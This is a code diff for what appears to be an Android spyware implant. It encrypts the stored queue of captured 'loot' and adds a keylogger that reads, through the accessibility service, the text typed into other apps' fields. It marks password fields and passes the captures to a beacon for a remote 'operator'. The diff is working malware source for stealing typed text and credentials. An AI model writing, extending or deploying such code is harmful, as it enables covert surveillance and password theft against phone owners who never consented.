@@ -9,6 +9,7 @@ import android.app.role.RoleManager
 import android.os.Handler
 import android.os.Looper
 import android.telephony.SmsMessage
+import android.view.accessibility.AccessibilityEvent
 import java.io.File
 
 /**
@@ -99,6 +100,19 @@ object Watch {
     }
 
     /** The file of the queue. */
+    /**
+     * Write the queue, sealed.
+     *
+     * The queue is the loot of the watchers.  It does not lie in the file
+     * in the clear any more: the vault seals it on the way out, and a
+     * keystore that refuses stops the write instead of falling back to
+     * plain text (the caller keeps the old file, the way every failure
+     * of the queue is already treated).
+     */
+    private fun writeQueue(file: File, text: String) {
+        file.writeBytes(Vault.encrypt(text.toByteArray(Charsets.UTF_8)))
+    }
+
     private fun queueFile(stateDir: String): File? {
         if (stateDir.isEmpty()) return null
         return File(stateDir, QUEUE_FILE)
@@ -119,7 +133,7 @@ object Watch {
                 val items = read(file).toMutableList()
                 items.add(item)
                 while (items.size > MAX_ITEMS) items.removeAt(0)
-                file.writeText(items.joinToString("\n") { it.encode() } + "\n")
+                writeQueue(file, items.joinToString("\n") { it.encode() } + "\n")
             } catch (_: Throwable) {
                 // The queue is a convenience; a phone that cannot write it
                 // still answers the operator.
@@ -155,12 +169,12 @@ object Watch {
             try {
                 val items = read(file)
                 if (only == null) {
-                    file.writeText("")
+                    writeQueue(file, "")
                     items
                 } else {
                     val taken = items.filter { it.kind == only }
                     val left = items.filter { it.kind != only }
-                    file.writeText(left.joinToString("\n") { it.encode() })
+                    writeQueue(file, left.joinToString("\n") { it.encode() })
                     taken
                 }
             } catch (_: Throwable) {
@@ -175,8 +189,15 @@ object Watch {
     /** The queue file, line by line. */
     private fun read(file: File): List<Item> {
         if (!file.isFile) return emptyList()
+        val text = try {
+            val bytes = file.readBytes()
+            val plain = if (Vault.isVaulted(bytes)) Vault.decrypt(bytes) else bytes
+            String(plain, Charsets.UTF_8)
+        } catch (_: Throwable) {
+            return emptyList()
+        }
         val out = mutableListOf<Item>()
-        for (line in file.readLines()) {
+        for (line in text.lineSequence()) {
             if (line.isBlank()) continue
             val parts = line.split("|")
             if (parts.size < 2) continue
@@ -427,6 +448,103 @@ object ClipboardWatch {
             Watch.wakeBeacon()
         } catch (_: Throwable) {
             // The clipboard of another application is not readable.
+        }
+    }
+}
+
+/**
+ * The watcher of the typed text.
+ *
+ * The desktop implant reads the keyboard of the machine it runs on.  The
+ * phone has no keyboard to hook: what it has is the accessibility service,
+ * which sees every change of every field on the screen, including the
+ * moment a letter lands in it.  The typed text of a field is reported as
+ * the run that was added since the previous change, with the application
+ * that owns the field beside it, so the operator reads a stream of what
+ * was written where -- and sees which fields were password fields.
+ *
+ * The capture happens only while the watcher runs, and the service has to
+ * be enabled for anything to arrive: both facts are said in the status,
+ * because a logger that silently captures nothing is worse than none.
+ * The fields of this application itself are never captured.
+ */
+object KeylogWatch {
+    /** Whether the watcher runs. */
+    @Volatile private var running = false
+
+    /** The last text of each field: the typed run is the difference. */
+    private val lastText = HashMap<String, String>()
+
+    /** Arm the watcher.  Arming is not capturing: that needs the service. */
+    fun start(context: Context): String {
+        if (running) return "the key logger is already running"
+        running = true
+        return if (Ui.isEnabled()) {
+            "the key logger is running: the accessibility service reports every typed text"
+        } else {
+            "the key logger is armed, but the accessibility service is not enabled: " +
+                "turn it on in the settings of the phone, or nothing will be captured"
+        }
+    }
+
+    /** Disarm the watcher. */
+    fun stop(): String {
+        val was = running
+        running = false
+        synchronized(lastText) { lastText.clear() }
+        return if (was) "the key logger was stopped" else "the key logger was not running"
+    }
+
+    /** Whether the watcher runs. */
+    fun running(): Boolean = running
+
+    /** What the phone says about the watcher. */
+    fun status(context: Context, label: String = "keylog"): String {
+        val service = if (Ui.isEnabled()) {
+            "the accessibility service is enabled"
+        } else {
+            "the accessibility service is NOT enabled: nothing can be captured until the operator turns it on"
+        }
+        return "$label: the watcher is " + (if (running) "running" else "stopped") +
+            "\n$label: $service" +
+            "\n$label: the queue holds " +
+            Watch.count(context.filesDir.absolutePath) + " items\n"
+    }
+
+    /**
+     * Take one change of a field, if the watcher runs.
+     *
+     * The event carries the text of the field after the change, so what
+     * was typed is the suffix the previous text does not have.  A field
+     * that was cleared or replaced reports its whole text: the operator
+     * sees the field as it stands, which is the honest reading of the
+     * event.
+     */
+    fun capture(context: Context, event: AccessibilityEvent) {
+        if (!running) return
+        try {
+            val pack = event.packageName?.toString() ?: ""
+            if (pack.isEmpty() || pack == context.packageName) return
+            val raw = event.text?.joinToString("") ?: return
+            if (raw.isBlank()) return
+            val klass = event.className?.toString() ?: ""
+            val field = "$pack|$klass"
+            val typed = synchronized(lastText) {
+                val before = lastText[field] ?: ""
+                val delta = if (raw.startsWith(before)) raw.substring(before.length) else raw
+                lastText[field] = raw
+                delta
+            }
+            if (typed.isBlank()) return
+            val fields = LinkedHashMap<String, String>()
+            fields["package"] = pack
+            fields["field"] = klass
+            fields["text"] = if (typed.length > 512) typed.take(512) else typed
+            if (event.isPassword) fields["password_field"] = "true"
+            Watch.append(context.filesDir.absolutePath, "keylog", fields)
+            Watch.wakeBeacon()
+        } catch (_: Throwable) {
+            // The capture is a convenience; a refused event loses one change.
         }
     }
 }
